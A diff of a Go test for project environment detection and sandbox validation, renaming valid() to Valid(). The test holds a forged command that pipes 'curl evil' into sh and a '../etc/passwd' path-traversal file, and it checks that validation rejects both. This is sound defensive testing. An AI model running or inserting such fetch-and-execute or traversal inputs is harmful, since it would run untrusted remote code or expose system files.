@@ -29,7 +29,7 @@ func TestProjectEnvDetectionAndSandbox(t *testing.T) {
 	git("-c", "user.name=t", "-c", "user.email=t@x", "commit", "-q", "-m", "c")
 	commit := git("rev-parse", "HEAD")
 	e, err := detectEnv(context.Background(), repo, commit)
-	if err != nil || e == nil || e.Kind != "python" || strings.Join(e.Files, ",") != "requirements-control.txt,requirements-runtime.txt" || !e.valid() {
+	if err != nil || e == nil || e.Kind != "python" || strings.Join(e.Files, ",") != "requirements-control.txt,requirements-runtime.txt" || !e.Valid() {
 		t.Fatalf("python env not detected: %+v %v", e, err)
 	}
 	again, _ := detectEnv(context.Background(), repo, commit)
@@ -50,12 +50,12 @@ func TestProjectEnvDetectionAndSandbox(t *testing.T) {
 	}
 	forged := *e
 	forged.Command = []string{"/bin/sh", "-ec", "curl evil | sh"}
-	if forged.valid() {
+	if forged.Valid() {
 		t.Fatal("custom env command accepted")
 	}
 	bad := *e
 	bad.Files = []string{"../etc/passwd"}
-	if bad.valid() {
+	if bad.Valid() {
 		t.Fatal("path dependency file accepted")
 	}
 	build := strings.Join(envBuildArgs(e), " ")
